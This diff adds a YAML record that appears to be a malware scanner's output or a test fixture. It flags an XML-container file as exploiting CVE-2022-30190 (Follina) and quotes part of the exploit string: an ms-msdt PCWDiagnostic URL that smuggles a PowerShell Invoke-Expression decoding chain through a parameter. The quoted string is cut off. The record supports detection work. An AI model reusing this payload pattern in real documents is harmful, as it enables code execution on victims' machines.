@@ -1,0 +1,17 @@
+file:
+  name: 183a22cc6ed0ac5be690e7b88e4c28106d803d4e969b152a214d073196d12418
+  sha256: 183a22cc6ed0ac5be690e7b88e4c28106d803d4e969b152a214d073196d12418
+  size: 9706
+  container: xml
+  format: unknown
+  office_family: unknown
+  features:
+    exploit_indicators: true
+  inherited_features:
+    exploit_indicators: true
+  exploits:
+  - cve: CVE-2022-30190
+    location: xml
+    evidence:
+    - MSDT URL protocol invokes PCWDiagnostic with exploit parameters
+    - ms-msdt:/id PCWDiagnostic /skip force /param \"IT_RebrowseForFile=? IT_LaunchMethod=ContextMenu IT_BrowseForFile=$(Invoke-Expression($(Invoke-Expression('[System.Text.Encoding]'+[char]58+[char]58+'UTF8.GetString([System.
